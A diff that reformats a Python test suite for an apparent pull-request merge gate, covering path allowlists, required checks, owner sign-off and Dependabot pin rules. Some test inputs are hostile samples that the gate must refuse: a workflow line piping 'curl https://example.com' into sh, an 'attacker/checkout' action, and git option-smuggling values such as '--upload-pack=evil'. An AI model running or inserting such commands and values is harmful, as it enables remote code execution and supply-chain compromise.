@@ -129,8 +129,19 @@ def slow_runs(*given):
     return [run(name) for name in merge_ready.SLOW_JOBS if name not in named]
 
 
-def make_api(files=None, title="Update the plan", body="Refreshes section 4. See issue 15.", sha=SHA, state="clean", checks=None,
-             required=None, commits=None, base="main", counts=None, slow=True):
+def make_api(
+    files=None,
+    title="Update the plan",
+    body="Refreshes section 4. See issue 15.",
+    sha=SHA,
+    state="clean",
+    checks=None,
+    required=None,
+    commits=None,
+    base="main",
+    counts=None,
+    slow=True,
+):
     files = files if files is not None else [file_entry("docs/product/flow.md")]
     commits = commits if commits is not None else [{"commit": {"message": "Edit flow doc"}}]
     counts = counts or {}
@@ -140,8 +151,16 @@ def make_api(files=None, title="Update the plan", body="Refreshes section 4. See
     return FakeApi(
         {
             **state_pages(labelled(CURRENT), closed_issue(PREVIOUS, 18)),
-            pulls: {"head": {"sha": sha}, "base": {"ref": base}, "title": title, "body": body, "mergeable_state": state, "draft": False,
-                     "changed_files": counts.get("files", len(files)), "commits": counts.get("commits", len(commits))},
+            pulls: {
+                "head": {"sha": sha},
+                "base": {"ref": base},
+                "title": title,
+                "body": body,
+                "mergeable_state": state,
+                "draft": False,
+                "changed_files": counts.get("files", len(files)),
+                "commits": counts.get("commits", len(commits)),
+            },
             pulls + "/files": files,
             pulls + "/commits": commits,
             f"repos/{REPO}/rules/branches/{base}": rules,
@@ -165,12 +184,15 @@ def go(api, sha=SHA, kind="working-draft-docs", resolver=None, flags=(), **kwarg
 PLAN_MD = "docs/PLAN.md"
 PLAN = "# Plan\n\nfirst\n\nb\n\nc\n\nd\n\nlast\n"
 STORIES = "# Stories\n\n## 1. Start\n\n**LIST-01 Story.**\n\n"
-TASKS_BASE = ('milestones = ["M1"]\n\n# Order within a milestone = priority.\n[[task]]\nid = "M1-01"\ntitle = "A"\nstatus = "todo"\n'
-              'assignee = "implementer"\nrisk_class = "B"\ndepends_on = []\nnotes = """\nfirst\nsecond\n"""\n\n'
-              '[[task]]\nid = "M1-02"\ntitle = "C"\nstatus = "done"\nassignee = "implementer"\nrisk_class = "B"\n'
-              'depends_on = []\n\n[[task]]\nid = "M1-O1"\ntitle = "B"\nstatus = "todo"\nassignee = "owner"\ndepends_on = []\n')
+TASKS_BASE = (
+    'milestones = ["M1"]\n\n# Order within a milestone = priority.\n[[task]]\nid = "M1-01"\ntitle = "A"\nstatus = "todo"\n'
+    'assignee = "implementer"\nrisk_class = "B"\ndepends_on = []\nnotes = """\nfirst\nsecond\n"""\n\n'
+    '[[task]]\nid = "M1-02"\ntitle = "C"\nstatus = "done"\nassignee = "implementer"\nrisk_class = "B"\n'
+    'depends_on = []\n\n[[task]]\nid = "M1-O1"\ntitle = "B"\nstatus = "todo"\nassignee = "owner"\ndepends_on = []\n'
+)
 TASKS_DONE = TASKS_BASE.replace('id = "M1-01"\ntitle = "A"\nstatus = "todo"', 'id = "M1-01"\ntitle = "A"\nstatus = "done"').replace(
-    'depends_on = []\n\n[[task]]\nid = "M1-O1"', 'depends_on = []\npr = 7\n\n[[task]]\nid = "M1-O1"')  # an agent task done, with its pr
+    'depends_on = []\n\n[[task]]\nid = "M1-O1"', 'depends_on = []\npr = 7\n\n[[task]]\nid = "M1-O1"'
+)  # an agent task done, with its pr
 
 
 REAL_GIT = merge_ready.GitMergeTree._git
@@ -232,8 +254,16 @@ class HappyPathTests(unittest.TestCase):
         self.assertEqual(len(api.merged), 1)
 
     def test_every_listed_working_draft_is_accepted(self):
-        names = ("docs/PLAN.md", "docs/product/stories.md", "docs/product/flow.md", "docs/product/rubric.md", "design/tokens.json",
-                 "docs/milestones/M1.md", "docs/product/wireframes/wireframes.html", "docs/product/wireframes/01-sign-in-dark.png")
+        names = (
+            "docs/PLAN.md",
+            "docs/product/stories.md",
+            "docs/product/flow.md",
+            "docs/product/rubric.md",
+            "design/tokens.json",
+            "docs/milestones/M1.md",
+            "docs/product/wireframes/wireframes.html",
+            "docs/product/wireframes/01-sign-in-dark.png",
+        )
         files = [file_entry(n) for n in names[:-1]] + [{"filename": names[-1], "status": "added"}]  # a png has no patch
         self.assertEqual(go(make_api(files=files))[0], 0)
 
@@ -260,9 +290,11 @@ class RefusalTests(unittest.TestCase):
 
     def test_required_check_red_pending_or_missing(self):
         pending = run("static", status="in_progress", conclusion=None)
-        cases = [([run("guards"), run("tasks", conclusion="failure"), run("static")], r"tasks.*failure"),
-                 ([run("guards"), run("tasks"), pending], r"static.*(pending|in_progress)"),
-                 ([run("guards"), run("tasks")], r"static.*(missing|no check run)")]
+        cases = [
+            ([run("guards"), run("tasks", conclusion="failure"), run("static")], r"tasks.*failure"),
+            ([run("guards"), run("tasks"), pending], r"static.*(pending|in_progress)"),
+            ([run("guards"), run("tasks")], r"static.*(missing|no check run)"),
+        ]
         for conclusion in ("skipped", "neutral", "cancelled", "timed_out", "action_required"):  # none of these is success
             cases.append(([run("guards"), run("tasks", conclusion=conclusion), run("static")], rf"tasks.*{conclusion}"))
         cases += [([run("tasks"), run("static")], r"guards.*missing"), ([run("guards", conclusion="skipped"), run("tasks"), run("static")], r"guards.*skipped")]
@@ -292,8 +324,10 @@ class RefusalTests(unittest.TestCase):
         self.refused(make_api(files=files), r"docs/product/flow\.md", kind="tasks-sync")
 
     def test_dotdot_path_and_rename_out_of_the_allowed_paths_are_refused(self):
-        for entry, reason in ((file_entry("docs/product/../../scripts/x.py"), r"\.\."),
-                              (file_entry("docs/product/new.md", status="renamed", previous="scripts/guards.sh"), r"scripts/guards\.sh")):
+        for entry, reason in (
+            (file_entry("docs/product/../../scripts/x.py"), r"\.\."),
+            (file_entry("docs/product/new.md", status="renamed", previous="scripts/guards.sh"), r"scripts/guards\.sh"),
+        ):
             with self.subTest(reason=reason):
                 self.refused(make_api(files=[entry]), reason)
 
@@ -323,11 +357,15 @@ class RefusalTests(unittest.TestCase):
 
     def test_dependabot_workflow_changes_beyond_a_repin_are_refused(self):
         evil, other = PIN_NEW.replace("actions/checkout", "attacker/checkout"), SUB_NEW.replace("/init@", "/analyze@")
-        patches = [f"@@ -3 +3 @@\n-{PIN_OLD}\n+{evil}", f"@@ -3 +3 @@\n-{SUB_OLD}\n+{other}",  # another action or sub-path
-                   f"@@ -3,2 +3,3 @@\n-{PIN_OLD}\n+{PIN_NEW}\n+      - run: curl https://example.com | sh",  # an extra line
-                   f"@@ -3 +3 @@\n-{PIN_OLD}\n+      - uses: actions/checkout@v7",  # a tag, not a sha
-                   f"@@ -3 +3,2 @@\n {PIN_OLD}\n+{PIN_NEW}", f"@@ -3,2 +3 @@\n {PIN_NEW}\n-{PIN_OLD}",  # an added or a removed step
-                   f"@@ -3,3 +3,3 @@\n-{PIN_OLD}\n     with: {{}}\n+{PIN_NEW}"]  # R2-02: a pin moved across context lines
+        patches = [
+            f"@@ -3 +3 @@\n-{PIN_OLD}\n+{evil}",
+            f"@@ -3 +3 @@\n-{SUB_OLD}\n+{other}",  # another action or sub-path
+            f"@@ -3,2 +3,3 @@\n-{PIN_OLD}\n+{PIN_NEW}\n+      - run: curl https://example.com | sh",  # an extra line
+            f"@@ -3 +3 @@\n-{PIN_OLD}\n+      - uses: actions/checkout@v7",  # a tag, not a sha
+            f"@@ -3 +3,2 @@\n {PIN_OLD}\n+{PIN_NEW}",
+            f"@@ -3,2 +3 @@\n {PIN_NEW}\n-{PIN_OLD}",  # an added or a removed step
+            f"@@ -3,3 +3,3 @@\n-{PIN_OLD}\n     with: {{}}\n+{PIN_NEW}",
+        ]  # R2-02: a pin moved across context lines
         for patch in patches:
             with self.subTest(patch=patch):
                 files = [file_entry(".github/workflows/ci.yml", patch=patch)]
@@ -341,8 +379,11 @@ class RefusalTests(unittest.TestCase):
     def test_sign_off_that_removes_not_owner_approved_is_refused(self):
         """R3-01: turning a working draft into an approved doc is the owner's call, whatever the file."""
         flip = "@@ -3 +3 @@\n-Status: working draft, merged as the baseline; not owner-approved (see issue #15).\n+Status: approved by the owner, 2026-11-18."
-        no_patch = [{"filename": "docs/product/stories.md", "status": "modified"}, {"filename": "docs/PLAN.md", "status": "removed"},
-                    {"filename": "docs/product/wireframes/p.png", "status": "renamed", "previous_filename": "docs/PLAN.md"}]  # R4-01
+        no_patch = [
+            {"filename": "docs/product/stories.md", "status": "modified"},
+            {"filename": "docs/PLAN.md", "status": "removed"},
+            {"filename": "docs/product/wireframes/p.png", "status": "renamed", "previous_filename": "docs/PLAN.md"},
+        ]  # R4-01
         for f in [file_entry(n, patch=flip) for n in ("docs/product/stories.md", "docs/PLAN.md", "design/tokens.json")] + no_patch:
             with self.subTest(f=f):
                 self.refused(make_api(files=[f]), re.escape(f["filename"]) + r".*not owner-approved")
@@ -356,8 +397,13 @@ class RefusalTests(unittest.TestCase):
 
     def test_dependabot_manifests_go_to_the_owner(self):
         """R2-01: manifests whose content is not checked (a `test` script, postinstall, a requirement URL) are outside the kind."""
-        for name in ("firebase/package.json", "firebase/package-lock.json", "gradle/libs.versions.toml", "scripts/requirements-lint.txt",
-                     "app/build.gradle.kts"):
+        for name in (
+            "firebase/package.json",
+            "firebase/package-lock.json",
+            "gradle/libs.versions.toml",
+            "scripts/requirements-lint.txt",
+            "app/build.gradle.kts",
+        ):
             with self.subTest(name=name):
                 self.refused(make_api(files=[file_entry(name)]), rf"outside kind dependabot: {re.escape(name)}", kind="dependabot")
 
@@ -417,8 +463,11 @@ class PinTagTests(unittest.TestCase):
         self.refused(pin_files(), r"ci\.yml.*actions/checkout.*v7\.1\.0.*" + "9" * 7 + ".*" + "c" * 7, fake_resolver(table))
 
     def test_missing_or_empty_tag_comment_is_refused(self):
-        for new in ("      - uses: actions/checkout@" + "c" * 40, "      - uses: actions/checkout@" + "c" * 40 + " #",
-                    "      - uses: actions/checkout@" + "c" * 40 + "   # "):
+        for new in (
+            "      - uses: actions/checkout@" + "c" * 40,
+            "      - uses: actions/checkout@" + "c" * 40 + " #",
+            "      - uses: actions/checkout@" + "c" * 40 + "   # ",
+        ):
             with self.subTest(new=new):
                 calls = []
                 self.refused(pin_files(new=new), r"ci\.yml.*actions/checkout.*tag comment", fake_resolver(calls=calls))
@@ -494,8 +543,10 @@ class LsRemoteResolverTests(unittest.TestCase):
         self.assertTrue(kwargs.get("timeout"), "a hung network must not hang the merge agent")
 
     def test_annotated_tag_is_dereferenced_to_its_commit(self):
-        for lines in ((f"{self.TAG_OBJ}\trefs/tags/v7.1.0", f"{self.COMMIT}\trefs/tags/v7.1.0^{{}}"),  # either output order
-                      (f"{self.COMMIT}\trefs/tags/v7.1.0^{{}}", f"{self.TAG_OBJ}\trefs/tags/v7.1.0")):
+        for lines in (
+            (f"{self.TAG_OBJ}\trefs/tags/v7.1.0", f"{self.COMMIT}\trefs/tags/v7.1.0^{{}}"),  # either output order
+            (f"{self.COMMIT}\trefs/tags/v7.1.0^{{}}", f"{self.TAG_OBJ}\trefs/tags/v7.1.0"),
+        ):
             with self.subTest(lines=lines):
                 self.assertEqual(self.resolve(FakeRun("\n".join(lines) + "\n")), self.COMMIT)
 
@@ -517,8 +568,14 @@ class LsRemoteResolverTests(unittest.TestCase):
                 self.resolve(runner)
 
     def test_a_repo_or_tag_that_could_smuggle_an_option_or_a_url_is_refused_before_git_runs(self):
-        for repo, tag in (("actions/checkout", "--upload-pack=evil"), ("actions/checkout", "v1 refs/heads/main"), ("-o/evil", "v1"),
-                          ("actions/checkout/../x", "v1"), ("evil.example/x@y", "v1"), ("actions", "v1")):
+        for repo, tag in (
+            ("actions/checkout", "--upload-pack=evil"),
+            ("actions/checkout", "v1 refs/heads/main"),
+            ("-o/evil", "v1"),
+            ("actions/checkout/../x", "v1"),
+            ("evil.example/x@y", "v1"),
+            ("actions", "v1"),
+        ):
             with self.subTest(repo=repo, tag=tag):
                 runner = FakeRun(f"{self.COMMIT}\trefs/tags/v1\n")
                 with self.assertRaises(merge_ready.PinError):
@@ -566,8 +623,14 @@ class SlowJobTests(unittest.TestCase):
         self.assertEqual(go(make_api(checks=[*(run(c) for c in REQUIRED), run("analyze (java-kotlin)", conclusion="skipped")]))[0], 0)
 
     def test_slow_unrun_names_the_jobs_that_are_missing_or_whose_latest_run_was_skipped(self):
-        runs = [run("ui", conclusion="skipped"), run("pit", conclusion="skipped"), run("pit", rid=2), run("static", conclusion="skipped"),
-                run("firebase", app=999, slug="other"), run("screenshots", status="queued", conclusion=None)]
+        runs = [
+            run("ui", conclusion="skipped"),
+            run("pit", conclusion="skipped"),
+            run("pit", rid=2),
+            run("static", conclusion="skipped"),
+            run("firebase", app=999, slug="other"),
+            run("screenshots", status="queued", conclusion=None),
+        ]
         self.assertEqual(merge_ready.slow_unrun(runs), ["firebase", "release-smoke", "ui"])
 
     def test_a_skip_replaces_an_earlier_run_of_a_slow_job_only(self):  # R1-04: startup.yml adds a skipped run on every unrelated label
@@ -605,10 +668,18 @@ class UsageTests(unittest.TestCase):
         self.assertIn("unknown kind", res.stderr + res.stdout)
 
     def test_cli_bad_arguments(self):
-        for args in (("x", SHA, "dependabot"), ("12", "abc", "dependabot"), ("12", SHA), ("12", SHA, "dependabot", "extra"), (),
-                     ("--approval", "12", SHA, "owner-batch"), ("--approval", "x", "12", SHA, "owner-batch"),  # no value, or not a comment id
-                     ("--approval", "5", "12", SHA, "general"),  # an approval belongs to owner-batch only
-                     ("--wait", "--wait", "12", SHA, "general", "extra"), ("--bogus", "12", SHA, "general")):
+        for args in (
+            ("x", SHA, "dependabot"),
+            ("12", "abc", "dependabot"),
+            ("12", SHA),
+            ("12", SHA, "dependabot", "extra"),
+            (),
+            ("--approval", "12", SHA, "owner-batch"),
+            ("--approval", "x", "12", SHA, "owner-batch"),  # no value, or not a comment id
+            ("--approval", "5", "12", SHA, "general"),  # an approval belongs to owner-batch only
+            ("--wait", "--wait", "12", SHA, "general", "extra"),
+            ("--bogus", "12", SHA, "general"),
+        ):
             with self.subTest(args=args):
                 res = self.cli(*args)
                 self.assertEqual(res.returncode, 2, res.stderr)  # a usage error, before any API call (R2-03)
@@ -658,13 +729,15 @@ class SignOffTests(unittest.TestCase):
                     self.assertEqual(code, 0, text)
 
     def test_a_reworded_misplaced_or_quoted_status_is_refused_even_when_the_phrase_survives(self):
-        bad = {"sign-off that quotes the phrase": doc_text("Status: approved by the owner, 2026-11-21 (was: not owner-approved (see issue #15))."),
-               "status pushed below the top": doc_text(lines_before=30),
-               "status in a code fence": "# T\n\n```\n" + DRAFT + "\n```\n",
-               "status in a quote": "# T\n\n> " + DRAFT + "\n",
-               "no issue reference": doc_text("Status: working draft; not owner-approved."),
-               "not a working draft": doc_text("Status: final; not owner-approved (see issue #15)."),
-               "phrase only in the body": "# T\n\nText.\n\nThis part is not owner-approved (see issue #15).\n"}
+        bad = {
+            "sign-off that quotes the phrase": doc_text("Status: approved by the owner, 2026-11-21 (was: not owner-approved (see issue #15))."),
+            "status pushed below the top": doc_text(lines_before=30),
+            "status in a code fence": "# T\n\n```\n" + DRAFT + "\n```\n",
+            "status in a quote": "# T\n\n> " + DRAFT + "\n",
+            "no issue reference": doc_text("Status: working draft; not owner-approved."),
+            "not a working draft": doc_text("Status: final; not owner-approved (see issue #15)."),
+            "phrase only in the body": "# T\n\nText.\n\nThis part is not owner-approved (see issue #15).\n",
+        }
         for kind, name in self.KINDS:
             for why, head in bad.items():
                 with self.subTest(kind=kind, name=name, why=why):
@@ -684,26 +757,31 @@ class SignOffTests(unittest.TestCase):
                 self.assertEqual(self.attempt(kind, "docs/milestones/M2.md", doc_text(), status="added")[0], 0)
 
     def test_a_renamed_draft_is_judged_against_the_old_file_at_the_base(self):
-        code, text, api = self.attempt("working-draft-docs", "docs/milestones/M1b.md", "# T\n\nNo status.\n", status="renamed",
-                                       previous="docs/milestones/M1.md")
+        code, text, api = self.attempt(
+            "working-draft-docs", "docs/milestones/M1b.md", "# T\n\nNo status.\n", status="renamed", previous="docs/milestones/M1.md"
+        )
         self.assertNotEqual(code, 0, text)
         self.assertRegex(text, r"status paragraph")
 
     def test_a_rename_to_another_extension_or_an_upper_case_md_is_still_judged(self):  # R1-02: the extension of either name, casefolded
         approved = doc_text("Status: approved by the owner, 2026-11-22 (was: not owner-approved (see issue #15)).")
-        bad = {"draft renamed to .txt": ("docs/milestones/M1.txt", approved, "renamed", "docs/milestones/M1.md"),
-               "draft renamed to .MD": ("docs/milestones/M1.MD", approved, "renamed", "docs/milestones/M1.md"),
-               "draft renamed from .MD to .txt": ("docs/milestones/M1.txt", approved, "renamed", "docs/milestones/M1.MD"),
-               "new .MD without a status": ("docs/milestones/M2.MD", "# M2\n\nNo status.\n", "added", None),
-               "new .Md without a status": ("docs/milestones/M2.Md", "# M2\n\nNo status.\n", "added", None)}
+        bad = {
+            "draft renamed to .txt": ("docs/milestones/M1.txt", approved, "renamed", "docs/milestones/M1.md"),
+            "draft renamed to .MD": ("docs/milestones/M1.MD", approved, "renamed", "docs/milestones/M1.md"),
+            "draft renamed from .MD to .txt": ("docs/milestones/M1.txt", approved, "renamed", "docs/milestones/M1.MD"),
+            "new .MD without a status": ("docs/milestones/M2.MD", "# M2\n\nNo status.\n", "added", None),
+            "new .Md without a status": ("docs/milestones/M2.Md", "# M2\n\nNo status.\n", "added", None),
+        }
         for why, (name, head, status, previous) in bad.items():
             with self.subTest(why=why):
                 code, text, api = self.attempt("working-draft-docs", name, head, status=status, previous=previous)
                 self.assertNotEqual(code, 0, text)
                 self.assertRegex(text, r"status paragraph")
                 self.assertEqual(api.merged, [])
-        for why, (name, status, previous) in {"rename that keeps the status": ("docs/milestones/M1.txt", "renamed", "docs/milestones/M1.md"),
-                                              "new .MD with a status": ("docs/milestones/M2.MD", "added", None)}.items():
+        for why, (name, status, previous) in {
+            "rename that keeps the status": ("docs/milestones/M1.txt", "renamed", "docs/milestones/M1.md"),
+            "new .MD with a status": ("docs/milestones/M2.MD", "added", None),
+        }.items():
             with self.subTest(why=why):
                 self.assertEqual(self.attempt("working-draft-docs", name, doc_text(), status=status, previous=previous)[0], 0)
         for name in ("docs/product/wireframes/01-sign-in-dark.png", "docs/milestones/notes.txt"):  # never a draft in either name: not held to it
@@ -740,10 +818,13 @@ class EmptyPatchTests(unittest.TestCase):
     """R5-01: an entry with `"patch": ""` (the API sends that for some changes) is a missing patch, not a diff with nothing in it."""
 
     def test_every_check_that_needs_a_patch_refuses_an_empty_one(self):
-        cases = (("working-draft-docs", "docs/milestones/M1.md", r"no patch"), ("general", "docs/PLAN.md", r"no patch"),
-                 ("general", "app/src/main/kotlin/dk/bjarkebjarke/tally/A.kt", r"no patch"),
-                 ("dependabot", ".github/workflows/ci.yml", r"no patch from the API"),
-                 ("dependabot", "gradle/wrapper/gradle-wrapper.properties", r"no patch from the API"))
+        cases = (
+            ("working-draft-docs", "docs/milestones/M1.md", r"no patch"),
+            ("general", "docs/PLAN.md", r"no patch"),
+            ("general", "app/src/main/kotlin/dk/bjarkebjarke/tally/A.kt", r"no patch"),
+            ("dependabot", ".github/workflows/ci.yml", r"no patch from the API"),
+            ("dependabot", "gradle/wrapper/gradle-wrapper.properties", r"no patch from the API"),
+        )
         for kind, name, reason in cases:
             for patch in ("", None):
                 with self.subTest(kind=kind, name=name, patch=patch):
@@ -781,9 +862,11 @@ class GhApiTests(unittest.TestCase):
 
     def test_a_flake_status_is_retried_and_the_second_answer_counts(self):
         for status in (429, 500, 502, 503, 504):
-            for form, err in (("json message", f"gh: Server Error (HTTP {status})"),
-                              ("html or empty body", f"gh: HTTP {status}"),  # R1-01: gh prints both forms
-                              ("after a note line", f"note: retry later\ngh: HTTP {status}\n")):
+            for form, err in (
+                ("json message", f"gh: Server Error (HTTP {status})"),
+                ("html or empty body", f"gh: HTTP {status}"),  # R1-01: gh prints both forms
+                ("after a note line", f"note: retry later\ngh: HTTP {status}\n"),
+            ):
                 with self.subTest(status=status, form=form):
                     value, argv, sleeps = self.call((1, "<html>Bad Gateway</html>", err), (0, '{"ok": 1}', ""))
                     self.assertEqual(value, {"ok": 1})
@@ -798,12 +881,19 @@ class GhApiTests(unittest.TestCase):
         self.assertIn(f"sha={SHA}", argv[0])
 
     def test_other_statuses_and_a_number_in_a_message_are_not_retried(self):
-        errors = {"not mergeable": "gh: Pull Request is not mergeable (HTTP 405)", "head moved": "gh: Head branch was modified (HTTP 409)",
-                  "validation": "gh: Validation Failed (HTTP 422)", "not found": "gh: Not Found (HTTP 404)", "forbidden": "gh: Forbidden (HTTP 403)",
-                  "no status": "gh: error connecting to api.github.com",
-                  "502 in the message": "gh: PR 502 is not mergeable, 429 files changed, sha 5030a (HTTP 405)",
-                  "bare form of another status": "gh: HTTP 404", "bare form with text after it": "gh: HTTP 502 was expected here",
-                  "bare form quoted in a message": "gh: PR text says gh: HTTP 502 (HTTP 409)", "bare form inside a line": "see gh: HTTP 502"}
+        errors = {
+            "not mergeable": "gh: Pull Request is not mergeable (HTTP 405)",
+            "head moved": "gh: Head branch was modified (HTTP 409)",
+            "validation": "gh: Validation Failed (HTTP 422)",
+            "not found": "gh: Not Found (HTTP 404)",
+            "forbidden": "gh: Forbidden (HTTP 403)",
+            "no status": "gh: error connecting to api.github.com",
+            "502 in the message": "gh: PR 502 is not mergeable, 429 files changed, sha 5030a (HTTP 405)",
+            "bare form of another status": "gh: HTTP 404",
+            "bare form with text after it": "gh: HTTP 502 was expected here",
+            "bare form quoted in a message": "gh: PR text says gh: HTTP 502 (HTTP 409)",
+            "bare form inside a line": "see gh: HTTP 502",
+        }
         for why, err in errors.items():
             for method in ("get", "put"):
                 with self.subTest(why=why, method=method):
@@ -833,11 +923,20 @@ class GeneralKindTests(unittest.TestCase):
         self.assertEqual(api.merged, [], "a refused PR must not be merged")
         self.assertRegex(text, reason)
 
-    ALLOWED = ("app/src/main/kotlin/dk/bjarkebjarke/tally/Lists.kt", "app/src/main/res/values/strings.xml", "app/src/main/res/values-da/strings.xml",
-               "app/src/test/kotlin/dk/bjarkebjarke/tally/ListsTest.kt", "app/src/androidTest/kotlin/dk/bjarkebjarke/tally/ListsUiTest.kt",
-               "core/domain/src/main/kotlin/dk/bjarkebjarke/tally/domain/Lists.kt",
-               "core/domain/src/test/kotlin/dk/bjarkebjarke/tally/domain/ListsTest.kt",
-               "docs/PLAN.md", "docs/milestones/M1.md", "docs/adr/0002-x.md", "docs/metrics/m0-backfill.txt", "README.md")
+    ALLOWED = (
+        "app/src/main/kotlin/dk/bjarkebjarke/tally/Lists.kt",
+        "app/src/main/res/values/strings.xml",
+        "app/src/main/res/values-da/strings.xml",
+        "app/src/test/kotlin/dk/bjarkebjarke/tally/ListsTest.kt",
+        "app/src/androidTest/kotlin/dk/bjarkebjarke/tally/ListsUiTest.kt",
+        "core/domain/src/main/kotlin/dk/bjarkebjarke/tally/domain/Lists.kt",
+        "core/domain/src/test/kotlin/dk/bjarkebjarke/tally/domain/ListsTest.kt",
+        "docs/PLAN.md",
+        "docs/milestones/M1.md",
+        "docs/adr/0002-x.md",
+        "docs/metrics/m0-backfill.txt",
+        "README.md",
+    )
 
     def test_the_allowlisted_classes_are_merged(self):  # owner decision #15 7058755858: only an allowlist merges as general
         api = make_api(files=[file_entry(n) for n in self.ALLOWED])
@@ -855,19 +954,27 @@ class GeneralKindTests(unittest.TestCase):
                 self.assertEqual([m[1]["sha"] for m in api.merged], [SHA])
 
     def test_core_android_test_paths_that_stay_owner_only_are_refused(self):  # negative cases of the androidTest widening
-        names = ("core/testing/src/androidTest/kotlin/dk/bjarkebjarke/tally/testing/X.kt",  # core/testing stays a gate
-                 "core/data/src/androidTest/kotlin/dk/bjarkebjarke/tally/architecture/NewRule.kt",
-                 "core/data/src/androidTest/kotlin/dk/bjarkebjarke/tally/data/NoNetworkTest.kt",
-                 "core/data/src/androidTest/kotlin/dk/bjarkebjarke/tally/data/RobolectricWiringTest.kt",
-                 "core/data/src/androidTest/kotlin/dk/bjarkebjarke/tally/testing/BlockingSelectorProvider.kt",
-                 "core/data/src/androidTest/kotlin/dk/bjarkebjarke/tally/data/ProjectConfig.kt",
-                 "core/data/src/androidTest/AndroidManifest.xml", "core/data/src/androidTest/res/values/strings.xml",
-                 "core/data/src/androidTest/kotlin/dk/bjarkebjarke/tally/data/Notes.md",
-                 "core/data/src/androidTest/kotlin/dk/bjarkebjarke/tally/../X.kt", "core/data/src/androidTest/kotlin/dk/bjarkebjarke/tally/.hidden.kt",
-                 "core/data/src/androidTest/kotlin/dk/bjarkebjarke/tally/.d/X.kt", "core/data/src/androidTest/java/dk/bjarkebjarke/tally/X.kt",
-                 "core/data/src/androidTest/kotlin/dk/bjarkebjarke/other/X.kt", "core/data/src/androidTest/kotlin/X.kt",
-                 "core/data/src/androidTest/X.kt", "core/data/src/androidTestDebug/kotlin/dk/bjarkebjarke/tally/X.kt",
-                 "core/src/androidTest/kotlin/dk/bjarkebjarke/tally/X.kt", "core/Data/src/androidTest/kotlin/dk/bjarkebjarke/tally/X.kt")
+        names = (
+            "core/testing/src/androidTest/kotlin/dk/bjarkebjarke/tally/testing/X.kt",  # core/testing stays a gate
+            "core/data/src/androidTest/kotlin/dk/bjarkebjarke/tally/architecture/NewRule.kt",
+            "core/data/src/androidTest/kotlin/dk/bjarkebjarke/tally/data/NoNetworkTest.kt",
+            "core/data/src/androidTest/kotlin/dk/bjarkebjarke/tally/data/RobolectricWiringTest.kt",
+            "core/data/src/androidTest/kotlin/dk/bjarkebjarke/tally/testing/BlockingSelectorProvider.kt",
+            "core/data/src/androidTest/kotlin/dk/bjarkebjarke/tally/data/ProjectConfig.kt",
+            "core/data/src/androidTest/AndroidManifest.xml",
+            "core/data/src/androidTest/res/values/strings.xml",
+            "core/data/src/androidTest/kotlin/dk/bjarkebjarke/tally/data/Notes.md",
+            "core/data/src/androidTest/kotlin/dk/bjarkebjarke/tally/../X.kt",
+            "core/data/src/androidTest/kotlin/dk/bjarkebjarke/tally/.hidden.kt",
+            "core/data/src/androidTest/kotlin/dk/bjarkebjarke/tally/.d/X.kt",
+            "core/data/src/androidTest/java/dk/bjarkebjarke/tally/X.kt",
+            "core/data/src/androidTest/kotlin/dk/bjarkebjarke/other/X.kt",
+            "core/data/src/androidTest/kotlin/X.kt",
+            "core/data/src/androidTest/X.kt",
+            "core/data/src/androidTestDebug/kotlin/dk/bjarkebjarke/tally/X.kt",
+            "core/src/androidTest/kotlin/dk/bjarkebjarke/tally/X.kt",
+            "core/Data/src/androidTest/kotlin/dk/bjarkebjarke/tally/X.kt",
+        )
         for name in names:
             with self.subTest(name=name):
                 self.assertTrue(merge_ready.owner_only(name))
@@ -884,10 +991,15 @@ class GeneralKindTests(unittest.TestCase):
                 self.assertTrue(any(p.fullmatch(name.replace("core/testing/", "core/data/")) for p in merge_ready.GENERAL_ALLOW))
 
     def test_kotlin_under_the_old_package_root_is_owner_only(self):  # M1-94: dev/listicles is no general root (no file left since M1-55)
-        for name in ("app/src/main/kotlin/dev/listicles/app/Lists.kt", "app/src/test/kotlin/dev/listicles/app/ListsTest.kt",
-                     "app/src/androidTest/kotlin/dev/listicles/app/ListsUiTest.kt", "core/domain/src/main/kotlin/dev/listicles/domain/Lists.kt",
-                     "core/domain/src/test/kotlin/dev/listicles/domain/ListsTest.kt",
-                     "core/data/src/androidTest/kotlin/dev/listicles/data/ListsTest.kt", "app/src/main/kotlin/dev/listicles/X.kt"):
+        for name in (
+            "app/src/main/kotlin/dev/listicles/app/Lists.kt",
+            "app/src/test/kotlin/dev/listicles/app/ListsTest.kt",
+            "app/src/androidTest/kotlin/dev/listicles/app/ListsUiTest.kt",
+            "core/domain/src/main/kotlin/dev/listicles/domain/Lists.kt",
+            "core/domain/src/test/kotlin/dev/listicles/domain/ListsTest.kt",
+            "core/data/src/androidTest/kotlin/dev/listicles/data/ListsTest.kt",
+            "app/src/main/kotlin/dev/listicles/X.kt",
+        ):
             with self.subTest(name=name):
                 self.assertTrue(merge_ready.owner_only(name))
                 self.assertFalse(any(p.fullmatch(name) for p in merge_ready.GENERAL_ALLOW))
@@ -896,32 +1008,72 @@ class GeneralKindTests(unittest.TestCase):
                 self.assertFalse(merge_ready.owner_only(new), new)  # the same file under the current root still merges as general
 
     def test_every_path_outside_the_allowlist_is_refused(self):  # fail closed: R6-01, R6-05, R6-03, R6-04 and everything unknown
-        names = ("firebase/.npmrc", "firebase/jest.config.cjs", "firebase/eslint.config.mjs", "firebase/nested/eslint.config.mjs",  # R6-01, R6-05, R6-03
-                 "scripts/shellcheckrc", "scripts/.shellcheckrc", "scripts/verify.sh", "scripts/new_tool.py",  # R6-04, scripts
-                 "app/build.gradle.kts", "build.gradle.kts", "gradle.properties", "ruff.toml", "mypy.ini", ".editorconfig", ".gitignore",
-                 "config/detekt/detekt.yml", "config/detekt/fixtures/Case.kt", "firebase/firestore.rules", "firebase/test/rules.test.ts",
-                 "app/src/main/AndroidManifest.xml", "app/proguard-rules.pro", "app/src/test/resources/robolectric.properties",
-                 "core/testing/src/main/kotlin/dk/bjarkebjarke/tally/testing/NoNetwork.kt", "core/domain/build.gradle.kts",
-                 "NEW_TOP_LEVEL.txt", "newdir/file.md", "app/src/main/kotlin/dk/bjarkebjarke/tally/Notes.md", "app/src/main/res/raw/x.sh",
-                 "app/src/main/kotlin/.hidden.kt", "app/src/main/res/.npmrc", "docs/.gitattributes",  # a new dotfile inside an allowlisted dir
-                 "app/src/test/kotlin/dk/bjarkebjarke/tally/NoNetworkInAppTest.kt",
-                 "app/src/test/kotlin/dk/bjarkebjarke/tally/RobolectricOfflineWiringTest.kt",  # gate tests
-                 "app/src/test/kotlin/dk/bjarkebjarke/tally/Junit4EngineTest.kt",
-                 "core/domain/src/test/kotlin/io/kotest/provided/ProjectConfig.kt",  # R7-01
